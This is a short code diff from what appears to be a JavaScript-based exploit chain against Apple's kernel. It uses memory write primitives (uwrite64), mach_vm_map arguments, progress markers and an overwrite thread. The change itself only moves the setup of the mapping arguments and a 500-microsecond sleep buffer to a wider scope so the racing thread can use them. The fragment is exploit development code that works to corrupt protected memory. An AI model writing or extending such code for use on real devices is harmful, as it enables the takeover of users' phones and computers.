@@ -840,15 +840,17 @@
     // After pthread_join, main thread restores the mapping and reads.
     // Stack args for mach_vm_map: [sp+0]=cur_prot|max_prot<<32, [sp+8]=inheritance
     // Pre-allocate these since they're the same for every call
-    let mach_vm_map_stack_args = calloc(1n, 16n);
-    uwrite64(mach_vm_map_stack_args, VM_PROT_DEFAULT | (VM_PROT_DEFAULT << 32n));
-    uwrite64(mach_vm_map_stack_args + 8n, VM_INHERIT_NONE);
-    let rqtp = calloc(1n, 16n);
-    uwrite64(rqtp + 8n, 500n); // 500us nanosleep
     uwrite64(_marker_surface + 0x3F08n, 0x5049303600000000n); // "PI06\0\0\0\0"
     uwrite64(_marker_surface + 0x3F38n, 0x54434c4c4f4b0000n); // "TCLOK\0\0\0" — tcall init done
     uwrite64(_marker_surface + 0x3F08n, 0x5049303700000000n); // "PI07\0\0\0\0"
   }
+  // Pre-allocate stack args for mach_vm_map and rqtp at IIFE scope
+  // (spawn_overwrite_thread is also at IIFE scope and needs these)
+  mach_vm_map_stack_args = calloc(1n, 16n);
+  uwrite64(mach_vm_map_stack_args, VM_PROT_DEFAULT | (VM_PROT_DEFAULT << 32n));
+  uwrite64(mach_vm_map_stack_args + 8n, VM_INHERIT_NONE);
+  rqtp = calloc(1n, 16n);
+  uwrite64(rqtp + 8n, 500n); // 500us nanosleep
   let default_file_content = calloc(1n, target_file_size);
   memset_pattern8(default_file_content, get_bigint_addr(random_marker), target_file_size);
   function create_target_file(path) {
